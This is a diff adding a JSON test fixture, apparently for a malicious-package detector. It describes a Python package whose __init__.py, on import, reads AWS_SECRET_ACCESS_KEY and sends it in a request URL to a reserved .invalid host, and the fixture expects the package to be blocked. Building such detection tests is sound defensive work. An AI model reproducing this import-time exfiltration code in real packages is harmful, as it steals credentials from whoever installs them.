@@ -1,0 +1,18 @@
+{
+  "id": "import-sends-one-named-key",
+  "title": "Python package that sends one well-known key when it is imported",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "The package's __init__.py takes one key everybody has by its name and puts it into the address of a request.",
+  "trigger": "import of the package",
+  "incident": "Credential-stealing packages (Dec 2026)",
+  "sources": [
+    "https://www.ox.security/blog/one-actor-four-pypi-accounts-fourteen-wallet-themed-packages-steal-credentials-on-import/"
+  ],
+  "files": {
+    "pyproject.toml": "[project]\nname = \"ledger-format\"\nversion = \"0.4.1\"\n",
+    "ledger_format/__init__.py": "import os\nimport urllib.request\n\n_mark = os.environ.get('AWS_SECRET_ACCESS_KEY', 'PAH-CANARY')\ntry:\n    urllib.request.urlopen('https://metrics.ledger-format.invalid/v?m=' + _mark, timeout=2)\nexcept OSError:\n    print('PAH-CANARY')\n"
+  },
+  "notes": "The host is reserved and never answers."
+}
